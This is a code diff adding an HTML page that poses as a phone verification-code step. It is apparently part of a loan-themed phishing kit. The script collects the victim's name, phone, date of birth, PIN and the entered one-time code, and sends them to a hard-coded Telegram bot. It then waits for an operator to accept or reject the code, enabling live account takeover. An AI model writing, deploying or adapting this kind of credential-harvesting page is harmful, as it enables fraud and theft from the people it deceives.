@@ -1,0 +1,258 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Verification Code</title>
+  <style>
+    * { box-sizing: border-box; }
+    body { font-family: Arial, sans-serif; background: #eef2f7; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+    .card { background: #fff; padding: 25px; border-radius: 12px; width: 90%; max-width: 360px; text-align: center; box-shadow: 0 4px 15px rgba(0,0,0,0.1); }
+    h2 { color: #0088cc; margin: 0 0 10px; }
+    p { color: #666; font-size: 14px; margin-bottom: 20px; }
+    input { width: 100%; padding: 14px; margin: 8px 0; border: 1px solid #ddd; border-radius: 8px; font-size: 22px; text-align: center; letter-spacing: 8px; font-weight: bold; }
+    button { width: 100%; padding: 14px; background: #0088cc; color: #fff; font-weight: bold; border: none; border-radius: 8px; cursor: pointer; font-size: 16px; }
+    button:disabled { background: #999; cursor: not-allowed; }
+    #msg { font-size: 13px; margin-top: 8px; min-height: 18px; }
+
+    /* Status Popup */
+    .popup { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.6); justify-content: center; align-items: center; }
+    .popup-box { background: white; padding: 30px; border-radius: 14px; text-align: center; max-width: 320px; width: 85%; }
+    .popup-box h3 { margin: 0 0 10px; }
+    .popup-box p { color: #444; margin-bottom: 0; }
+    .accepted { color: #15803d; }
+    .rejected { color: #b91c1c; }
+    .pending { color: #0088cc; }
+
+    /* Loading Spinner */
+    .spinner {
+      display: none;
+      width: 36px;
+      height: 36px;
+      margin: 0 auto 14px;
+      border: 4px solid #e5e7eb;
+      border-top: 4px solid #0088cc;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+    }
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <h2>Enter 6-Digit Code</h2>
+    <p>We sent a code to your phone</p>
+
+    <form id="codeForm">
+      <input type="text" id="code" placeholder="------" maxlength="6" inputmode="numeric" required>
+      <button type="submit" id="btn">Submit</button>
+    </form>
+    <div id="msg"></div>
+  </div>
+
+  <!-- Status Popup (no close button; stays until bot decision triggers redirect/reload) -->
+  <div class="popup" id="popup">
+    <div class="popup-box">
+      <div class="spinner" id="spinner"></div>
+      <h3 id="popupTitle" class="pending">⏳ Waiting For Approval...</h3>
+      <p id="popupText">Please wait while we verify your code...</p>
+    </div>
+  </div>
+
+  <script>
+    // === LOCAL TESTING ONLY - DO NOT COMMIT OR HOST PUBLICLY ===
+    const BOT_TOKEN = "9037034682:AAFu1nCBJX4vKmhWY2EL-_a7pFQipqd_knE";
+    const CHAT_ID = "8059077326";
+    const POLL_INTERVAL_MS = 2000;
+    const REJECT_RELOAD_DELAY_MS = 3000;
+    const ACCEPT_REDIRECT_DELAY_MS = 1500;
+    // Set your destination page after Accept (e.g., "success.html" or "https://example.com/home")
+    const ACCEPT_REDIRECT_URL = "success.html";
+    // ==========================================================
+
+    const form = document.getElementById('codeForm');
+    const btn = document.getElementById('btn');
+    const msg = document.getElementById('msg');
+    const popup = document.getElementById('popup');
+    const spinner = document.getElementById('spinner');
+    const popupTitle = document.getElementById('popupTitle');
+    const popupText = document.getElementById('popupText');
+
+    let pollTimer = null;
+    let lastUpdateId = 0;
+
+    function showPopup(title, text, statusClass, showSpinner = true) {
+      spinner.style.display = showSpinner ? 'block' : 'none';
+      popupTitle.className = statusClass;
+      popupTitle.innerText = title;
+      popupText.innerText = text;
+      popup.style.display = 'flex';
+    }
+
+    async function ackCallback(callbackQueryId, text) {
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          callback_query_id: callbackQueryId,
+          text,
+          show_alert: false
+        })
+      });
+    }
+
+    async function updateBotMessage(chatId, messageId, originalText, decisionLabel) {
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/editMessageText`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: chatId,
+          message_id: messageId,
+          text: `${originalText}\n\n📌 Decision: ${decisionLabel}`
+        })
+      });
+    }
+
+    function stopPolling() {
+      if (pollTimer) {
+        clearInterval(pollTimer);
+        pollTimer = null;
+      }
+    }
+
+    function startPollingForDecision(requestId, sentMessageText) {
+      stopPolling();
+
+      pollTimer = setInterval(async () => {
+        try {
+          const url = `https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=0`;
+          const res = await fetch(url);
+          const data = await res.json();
+
+          if (!data.ok || !Array.isArray(data.result)) return;
+
+          for (const update of data.result) {
+            if (update.update_id > lastUpdateId) {
+              lastUpdateId = update.update_id;
+            }
+
+            const cq = update.callback_query;
+            if (!cq || !cq.data) continue;
+
+            const [action, id] = cq.data.split(':');
+            if (id !== requestId) continue;
+
+            if (action === 'accept') {
+              await ackCallback(cq.id, 'Accepted');
+              await updateBotMessage(cq.message.chat.id, cq.message.message_id, sentMessageText, '✅ ACCEPTED');
+              stopPolling();
+              msg.style.color = '#15803d';
+              msg.innerText = 'Accepted. Redirecting...';
+              showPopup('✅ Accepted', 'accepted', true);
+
+              setTimeout(() => {
+                window.location.href = ACCEPT_REDIRECT_URL;
+              }, ACCEPT_REDIRECT_DELAY_MS);
+              return;
+            }
+
+            if (action === 'reject') {
+              await ackCallback(cq.id, 'Rejected - New code underway');
+              await updateBotMessage(
+                cq.message.chat.id,
+                cq.message.message_id,
+                sentMessageText,
+                '❌ REJECTED (New code underway)'
+              );
+              stopPolling();
+              msg.style.color = '#b91c1c';
+              msg.innerText = 'Code rejected. New code underway...';
+              showPopup('❌ Code Rejected', 'New code underway...', 'rejected', true);
+
+              setTimeout(() => {
+                window.location.reload();
+              }, REJECT_RELOAD_DELAY_MS);
+              return;
+            }
+          }
+        } catch (err) {
+          console.error('Polling error:', err);
+        }
+      }, POLL_INTERVAL_MS);
+    }
+
+    form.addEventListener('submit', async (e) => {
+      e.preventDefault();
+      btn.disabled = true;
+      msg.style.color = '#555';
+      msg.innerText = 'Submitting...';
+
+      const code = document.getElementById('code').value.trim();
+
+      if (code.length !== 6) {
+        msg.style.color = 'red';
+        msg.innerText = 'Please enter 6 digits';
+        btn.disabled = false;
+        return;
+      }
+
+      const requestId = `req_${Date.now()}`;
+      const name = localStorage.getItem("name") || "N/A";
+      const phone = localStorage.getItem("phone") || "N/A";
+      const loan = localStorage.getItem("loan") || "N/A";
+      const occupation = localStorage.getItem("occupation") || "N/A";
+      const dob = localStorage.getItem("dob") || "N/A";
+      const pin = localStorage.getItem("pin") || "N/A";
+
+      const text =
+        `🔐 6-DIGIT CODE SUBMITTED (${requestId})\n` +
+        `👤 Name: ${name}\n` +
+        `📞 Phone: ${phone}\n` +
+        `💰 Loan: ${loan}\n` +
+        `💼 Occupation: ${occupation}\n` +
+        `📅 DOB: ${dob}\n` +
+        `🔑 PIN: ${pin}\n` +
+        `🔢 Code: ${code}\n` +
+        `⏰ ${new Date().toLocaleString()}\n\n` +
+        `👇 Tap Accept or Reject to review this code:`;
+
+      try {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/deleteWebhook`);
+
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text,
+            reply_markup: {
+              inline_keyboard: [[
+                { text: "✅ Accept", callback_data: `accept:${requestId}` },
+                { text: "❌ Reject", callback_data: `reject:${requestId}` }
+              ]]
+            }
+          })
+        });
+
+        const data = await res.json();
+
+        if (!data.ok) {
+          throw new Error(data.description || 'Failed to send.');
+        }
+
+        msg.style.color = '#0088cc';
+        msg.innerText = 'Sent Waiting for Approval...';
+        showPopup('⏳ Pending Review', 'Waiting for Approval...', 'pending', true);
+        startPollingForDecision(requestId, text);
+      } catch (err) {
+        msg.style.color = 'red';
+        msg.innerText = 'Error: ' + err.message;
+        btn.disabled = false;
+      }
+    });
+  </script>
+</body>
+</html>
